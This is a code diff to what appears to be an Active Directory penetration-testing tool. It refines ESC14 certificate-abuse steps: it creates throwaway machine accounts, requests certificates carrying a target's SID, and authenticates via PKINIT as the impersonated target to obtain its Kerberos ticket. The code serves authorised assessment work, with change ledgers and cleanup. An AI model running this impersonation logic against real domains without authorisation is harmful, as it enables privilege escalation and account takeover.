@@ -26,7 +26,7 @@ from adscan_internal.services.adcs.esc_cleanup import (
     esc_rollback_scope,
     register_ldap_change,
 )
-from adscan_internal.services.adcs.esc_types import EscConfig, EscResult
+from adscan_internal.services.adcs.esc_types import EscConfig, EscResult, EscStepRefused
 from adscan_internal.services.ldap_transport_service import (
     ADscanLDAPConfig,
     ADscanLDAPConnection,
@@ -298,15 +298,25 @@ def _same_value(current: Optional[str], expected: Optional[str]) -> bool:
 
 
 def _acquire_machine_account(
-    config: EscConfig, ldap_cfg: ADscanLDAPConfig, *, purpose: str, method: str
+    config: EscConfig,
+    ldap_cfg: ADscanLDAPConfig,
+    *,
+    purpose: str,
+    method: str,
+    reuse_owned: bool = True,
 ):
     """Get the step's computer account through the provisioning SSOT.
 
     Synchronous (it drives its own event loop): call through
-    ``asyncio.to_thread``. ``acquire_controlled_machine_account`` re-reads the
-    actor's capacity, reuses the retained account under ``retain_one`` and
-    otherwise creates ``ADSCAN`` + 8 hex, recording the ledger entry and the
-    managed registry. Returns the lease, or ``None`` (reason already printed).
+    ``asyncio.to_thread``. ``acquire_controlled_machine_account`` reuses an
+    already-controlled account (step 0), re-reads the actor's capacity, reuses
+    the retained account under ``retain_one`` and otherwise creates ``ADSCAN`` +
+    8 hex, recording the ledger entry and the managed registry. Returns the
+    lease, or ``None`` (reason already printed).
+
+    ``reuse_owned`` is off for the weak-mapping victim, whose mapping attributes
+    the step rewrites and reverts: that belongs on a throwaway account, not on a
+    client host the assessment merely controls.
     """
     return acquire_controlled_machine_account(
         config.shell,
@@ -318,6 +328,10 @@ def _acquire_machine_account(
         step_scoped=True,
         ledger_kind="computer_account_created",
         respect_capacity=True,
+        reuse_owned=reuse_owned,
+        # The step enrolls on a member-computer template as this account, and a
+        # domain controller's own account holds no enrollment right there.
+        reuse_owned_domain_controllers=False,
     )
 
 
@@ -722,28 +736,57 @@ async def _run_esc14_write_access(config: EscConfig) -> EscResult:
         # on a group terminal that is KDC_ERR_C_PRINCIPAL_UNKNOWN. So enroll with NO
         # SAN UPN; the SID is kept (it is the target's own SID) so PKINIT still works
         # on patched DCs that enforce Strong Certificate Binding.
-        print_info(f"ESC14: requesting Machine certificate for {computer_name}...")
         _esc14_key_size = getattr(config, "min_key_size", None)
-        req_cfg = CertRequestConfig(
-            domain=config.auth_domain,
-            kdc_ip=config.auth_kdc,
-            ca_host=config.ca_host,
-            ca_name=config.ca_name,
-            template="Machine",
-            username=computer_name,
-            password=computer_password,
-            ca_fqdn=config.ca_fqdn,
-            upn="",
-            sid=target_sid,
-            dns_server=config.dns_server,
-            ledger_shell=config.shell,
-            ledger_domain=config.domain,
-            ledger_technique="ADCSESC14: machine certificate enrollment",
-            **({} if _esc14_key_size is None else {"key_size": int(_esc14_key_size)}),
-        )
-        req = await request_certificate_native(req_cfg, out)
+
+        async def _request_machine_certificate():
+            print_info(f"ESC14: requesting Machine certificate for {computer_name}...")
+            req_cfg = CertRequestConfig(
+                domain=config.auth_domain,
+                kdc_ip=config.auth_kdc,
+                ca_host=config.ca_host,
+                ca_name=config.ca_name,
+                template="Machine",
+                username=computer_name,
+                password=computer_password,
+                ca_fqdn=config.ca_fqdn,
+                upn="",
+                sid=target_sid,
+                dns_server=config.dns_server,
+                ledger_shell=config.shell,
+                ledger_domain=config.domain,
+                ledger_technique="ADCSESC14: machine certificate enrollment",
+                **({} if _esc14_key_size is None else {"key_size": int(_esc14_key_size)}),
+            )
+            return await request_certificate_native(req_cfg, out)
+
+        req = await _request_machine_certificate()
+        if not req.success and getattr(lease, "owned", False):
+            # The certification authority did not issue to the computer account
+            # the assessment already held (its enrollment rights are the
+            # client's to decide). That says nothing about the step itself, so
+            # it runs once more with an account created for it.
+            print_info(
+                "ESC14: the certification authority did not issue to the held "
+                f"computer account {computer_name}; using a new computer account."
+            )
+            fresh = await asyncio.to_thread(
+                _acquire_machine_account,
+                config,
+                ldap_cfg,
+                purpose="adcs_esc14",
+                method="ADCSESC14 — computer account creation",
+                reuse_owned=False,
+            )
+            if fresh is not None:
+                lease = fresh
+                computer_name = fresh.sam_account_name
+                computer_password = fresh.password
+                computer_dn = fresh.dn or ""
+                comp_change_id = fresh.ledger_change_id
+                delete_computer_at_end = _lease_is_step_scoped(fresh)
+                req = await _request_machine_certificate()
         if not req.success:
-            raise RuntimeError(f"Machine cert request failed: {req.error}")
+            raise EscStepRefused(f"Machine cert request failed: {req.error}")
 
         # Step 3: Compute altSecurityIdentities binding value from the cert
         from cryptography.hazmat.primitives.serialization import Encoding
@@ -842,7 +885,7 @@ async def _run_esc14_write_access(config: EscConfig) -> EscResult:
         )
         auth = await authenticate_with_cert_native(auth_cfg, out)
         if not auth.success:
-            raise RuntimeError(f"PKINIT failed: {auth.error}")
+            raise EscStepRefused(f"PKINIT failed: {auth.error}")
 
         # The attack now holds the impersonated target's TGT ccache. The cleanup
         # cascade tries it alongside any verified-privileged credential the session
@@ -906,6 +949,9 @@ async def run_esc14_weak_mapping(config: EscConfig) -> EscResult:
         ldap_cfg,
         purpose="adcs_esc14_victim",
         method=f"ADCSESC14 variant {variant} — victim machine account creation",
+        # The victim's mapping attributes are rewritten and reverted; do that on
+        # a throwaway account, never on a client host the assessment controls.
+        reuse_owned=False,
     )
     if lease is None:
         return EscResult(success=False, esc=14, error=_NO_MACHINE_ACCOUNT_ERROR)
@@ -1101,7 +1147,7 @@ async def _run_esc14_weak_mapping_scoped(
         )
         req = await request_certificate_native(req_cfg, out)
         if not req.success:
-            raise RuntimeError(f"Certificate request failed: {req.error}")
+            raise EscStepRefused(f"Certificate request failed: {req.error}")
 
         # Authenticate with the victim's certificate AS THE TARGET — the DC maps it
         # to the target via the target's weak altSecurityIdentities mapping.
@@ -1114,7 +1160,7 @@ async def _run_esc14_weak_mapping_scoped(
         )
         auth = await authenticate_with_cert_native(auth_cfg, out)
         if not auth.success:
-            raise RuntimeError(f"PKINIT failed: {auth.error}")
+            raise EscStepRefused(f"PKINIT failed: {auth.error}")
 
         elevated_delete_ccache = str(auth.ccache_path) if auth.ccache_path else None
 
